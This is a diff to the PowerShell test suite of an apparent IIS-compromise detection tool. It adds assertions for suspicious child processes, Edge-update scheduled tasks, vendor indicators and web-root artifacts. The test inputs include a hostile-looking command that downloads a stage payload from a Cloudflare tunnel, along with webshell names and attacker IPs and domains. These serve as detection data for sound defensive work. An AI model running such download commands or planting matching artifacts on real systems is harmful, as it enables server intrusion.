@@ -148,6 +148,8 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (@(Test-NemesProcess 'whoami.exe' 'w3wp.exe' 'whoami') -contains 'IIS-SUSPICIOUS-CHILD') 'Direct discovery child without cmd'
     Assert-True (@(Test-NemesProcess 'vbc.exe' 'w3wp.exe' '') -contains 'IIS-VB-COMPILER') 'VB compiler is a low-specificity lead'
     Assert-True (@(Test-NemesProcess 'MSBuild.exe' 'w3wp.exe' 'MSBuild.exe') -contains 'IIS-MSBUILD-CHILD') 'IIS worker launching MSBuild'
+    Assert-True (@(Test-NemesProcess 'cmd.exe' 'w3wp.exe' 'cmd.exe /c echo artex-1234') -contains 'PROCESS-ARTEX-ECHO') 'ARTEX echo command under IIS ancestry'
+    Assert-True (-not (@(Test-NemesProcess 'cmd.exe' 'explorer.exe' 'cmd.exe /c echo artex-1234') -contains 'PROCESS-ARTEX-ECHO')) 'ARTEX echo requires IIS ancestry'
     Assert-True (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'powershell.exe -c "iwr https://random.trycloudflare.com/stage.txt"') -contains 'IIS-POWERSHELL-CLOUDFLARE-TXT') 'IIS PowerShell Cloudflare TXT download'
     Assert-True (@(Test-NemesProcess 'powershell.exe' 'explorer.exe' 'iwr https://random.trycloudflare.com/stage.txt').Count -eq 0) 'Cloudflare TXT download outside IIS ancestry is not the direct-child rule'
     Assert-True (-not (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'iwr https://trycloudflare.com/stage.txt') -contains 'IIS-POWERSHELL-CLOUDFLARE-TXT')) 'Cloudflare base host does not match the reported tunnel subdomain shape'
@@ -177,6 +179,9 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
         Assert-True (Test-NemesReportedTaskName $name) "Reported ARTEX task $name"
     }
     Assert-True (-not (Test-NemesReportedTaskName 'WindowsUpdate')) 'Similar ARTEX task name is not matched'
+    Assert-True (Test-NemesEdgeUpdateTask '\MicrosoftEdgeUpdateTaskAB12' '<Command>C:\Temp\run.cmd</Command>') 'Reported Edge task and run.cmd action'
+    Assert-True (-not (Test-NemesEdgeUpdateTask '\MicrosoftEdgeUpdateTaskAB12' '<Command>setup.exe</Command>')) 'Edge task requires run.cmd action'
+    Assert-True (-not (Test-NemesEdgeUpdateTask '\MicrosoftEdgeUpdateTaskABCDE' '<Command>run.cmd</Command>')) 'Edge task suffix requires exactly four hex characters'
     Assert-True (Test-NemesTemporaryArtifact 'C:\Windows\System32\inetsrv\w3wp.exe' 'C:\Windows\Temp\nms') 'AhnLab TEMP nms artifact under IIS ancestry'
     Assert-True (Test-NemesTemporaryArtifact 'w3wp.exe' 'C:\Users\pool\AppData\Local\Temp\nn.txt') 'AhnLab TEMP nn.txt artifact under IIS ancestry'
     Assert-True (Test-NemesTemporaryArtifact 'w3wp.exe' 'C:\Windows\Temp\o') 'COGNNA TEMP o artifact'
@@ -228,6 +233,7 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
             Where-Object { $_.type -eq 'sha256' -and $_.source_id -eq 'benyoung-iis2bleed' }).Count -eq 2) 'Ben Young IIS2Bleed-related evidence hashes'
     Assert-True (@(Find-NemesTextIndicator 'Troj/ASPShel-AH Troj/FleetAg-A ATK/RevSocks-D CXmal/KillAV-HU' $iocs |
             Where-Object { $_.type -eq 'marker' -and $_.source_id -eq 'sophos' }).Count -eq 4) 'Sophos exact threat names'
+    Assert-True (@(Find-NemesTextIndicator '193.143.1.163 i.vietnam852.com NemesIIS-Audit/1.0' $iocs).Count -eq 3) 'New Sophos, Microsoft and Field Effect indicators'
     Assert-True (@(Find-NemesTextIndicator 'X-Marker: PWNED-abc123' $iocs |
             Where-Object { $_.type -eq 'marker' -and $_.value -eq 'PWNED-' }).Count -eq 1) 'Field Effect PWNED response prefix'
     Assert-True (@(Find-NemesTextIndicator 'sources 189.24.66.66 and 95.135.181.100' $iocs |
@@ -309,6 +315,13 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     $beacon = @(Read-NemesW3CLog $log ([datetime]'2026-12-12T00:00:00Z').ToUniversalTime() ([datetime]'2026-12-13T00:00:00Z').ToUniversalTime() $iocs |
         Where-Object Rule -eq 'RANSOMWARE-BEACON-REQUEST')
     Assert-True ($beacon.Count -eq 1 -and $beacon[0].Severity -eq 'High' -and $beacon[0].Line -eq 2) 'Huntress ransomware beacon request correlation'
+    @(
+        '#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query cs(User-Agent) sc-status'
+        '2026-12-12 16:00:02 198.51.100.9 GET /iispost.php - autohunt/1.0 404'
+    ) | Set-Content $log -Encoding UTF8
+    $autohunt = @(Read-NemesW3CLog $log ([datetime]'2026-12-12T00:00:00Z').ToUniversalTime() ([datetime]'2026-12-13T00:00:00Z').ToUniversalTime() $iocs |
+        Where-Object Rule -eq 'IIS-AUTOHUNT-REQUEST')
+    Assert-True ($autohunt.Count -eq 1 -and $autohunt[0].Severity -eq 'High') 'Autohunt User-Agent and /iispost.php request correlation'
     @(
         '#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query cs(User-Agent) sc-status'
         "2026-12-12 16:00:02 198.51.100.9 GET /x%E2%80%9D%E2%80%A8y - Mozilla/5.0 404"
@@ -442,6 +455,10 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     $fieldEffectRules = @(Get-NemesFileRule (Get-Item $fieldEffectWebshell) $true ([datetime]::UtcNow.AddYears(1)) $iocs)
     Assert-True ($fieldEffectRules.Rule -contains 'FILE-FIELDEFFECT-WEBSHELL-PATTERN') 'Field Effect webshell name in selected web root'
     Assert-True (@(Get-NemesFileRule (Get-Item $fieldEffectWebshell) $false ([datetime]::UtcNow.AddYears(1)) $iocs).Count -eq 0) 'Field Effect webshell name outside web roots is not flagged'
+    $nmsOutput = Join-Path $fieldEffectRoot 'nmsA1B2C3.txt'
+    'Synthetic output' | Set-Content $nmsOutput
+    Assert-True (@(Get-NemesFileRule (Get-Item $nmsOutput) $true $since $iocs).Rule -contains 'FILE-HARFANGLAB-NMS-OUTPUT') 'HarfangLab nms<hex>.txt web-root output pattern'
+    Assert-True (-not (@(Get-NemesFileRule (Get-Item $nmsOutput) $false $since $iocs).Rule -contains 'FILE-HARFANGLAB-NMS-OUTPUT')) 'HarfangLab nms output pattern is web-root scoped'
     foreach ($shellName in @('fm_ab12ff.aspx', 'Core_v12345.aspx')) {
         $shellPath = Join-Path $fieldEffectRoot $shellName
         'Synthetic test content' | Set-Content $shellPath
